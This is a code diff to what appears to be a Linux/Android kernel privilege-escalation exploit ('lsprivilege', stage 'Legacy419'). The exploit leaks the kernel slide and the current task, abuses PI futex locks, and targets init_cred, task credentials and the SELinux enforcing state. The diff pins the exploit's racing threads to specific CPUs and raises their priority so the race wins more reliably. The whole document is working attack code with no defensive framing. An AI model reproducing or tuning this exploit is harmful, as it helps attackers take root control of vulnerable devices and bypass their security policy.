@@ -89,6 +89,7 @@ namespace lsprivilege::session::backend {
             uint64_t text = 0, cur = 0;
             uint64_t init_task = 0, init_cred = 0, selinux_state = 0;
             uint32_t task_cred = 0, task_real_cred = 0, task_prio = 0;
+            int cpu_w = -1, cpu_h = -1;
             int sock = -1;
             int fs[8][6]{}; /* L, L2, M1, M2, Bf, K */
             int nfs = 0;
@@ -312,6 +313,13 @@ namespace lsprivilege::session::backend {
             const int idx = s->nfs - 1;
             int *f = s->fs[idx];
             s->tid_w = (int) syscall(SYS_gettid);
+            if (s->cpu_w >= 0) {
+                cpu_set_t set;
+                CPU_ZERO(&set);
+                CPU_SET(s->cpu_w, &set);
+                (void) sched_setaffinity(0, sizeof(set), &set);
+                (void) setpriority(PRIO_PROCESS, 0, -20);
+            }
             leak_own_stack(*s);
             __sync_synchronize();
             lock_pi(&f[4]);
@@ -379,6 +387,13 @@ namespace lsprivilege::session::backend {
             auto *s = static_cast<Legacy419 *>(arg);
             int *f = s->fs[s->nfs - 1];
             s->tid_hb = (int) syscall(SYS_gettid);
+            if (s->cpu_h >= 0) {
+                cpu_set_t set;
+                CPU_ZERO(&set);
+                CPU_SET(s->cpu_h, &set);
+                (void) sched_setaffinity(0, sizeof(set), &set);
+                (void) setpriority(PRIO_PROCESS, 0, -10);
+            }
             while (!s->hb_go) sched_yield();
             s->hb_started = 1;
             __sync_synchronize();
@@ -495,6 +510,24 @@ namespace lsprivilege::session::backend {
             return StageResult::Failed;
         }
         Legacy419 s{};
+        {
+            cpu_set_t allowed;
+            CPU_ZERO(&allowed);
+            if (sched_getaffinity(0, sizeof(allowed), &allowed) == 0) {
+                int cpus[CPU_SETSIZE];
+                int n = 0;
+                for (int i = 0; i < CPU_SETSIZE; i++) {
+                    if (CPU_ISSET(i, &allowed)) cpus[n++] = i;
+                }
+                if (n >= 2) {
+                    s.cpu_w = cpus[n - 1];
+                    s.cpu_h = cpus[n - 2];
+                } else if (n == 1) {
+                    s.cpu_w = cpus[0];
+                    s.cpu_h = cpus[0];
+                }
+            }
+        }
         s.init_task = decoded.offsets.init_task;
         s.init_cred = decoded.offsets.init_cred;
         s.selinux_state = decoded.offsets.selinux_enforcing >= 1
@@ -507,6 +540,7 @@ namespace lsprivilege::session::backend {
         if (s.sock < 0) return StageResult::Failed;
         if (!leak_slide(s) || !leak_current(s)) { close(s.sock); return StageResult::Failed; }
         s.task = s.text + s.init_task;
+        log_sync("legacy419: cpus W=%d H_B=%d\n", s.cpu_w, s.cpu_h);
         log_sync("legacy419: text=%016llx current=%016llx init_task=%llx init_cred=%llx selinux=%llx task_cred=%x\n",
                 (unsigned long long) s.text, (unsigned long long) s.cur,
                 (unsigned long long) s.init_task, (unsigned long long) s.init_cred,
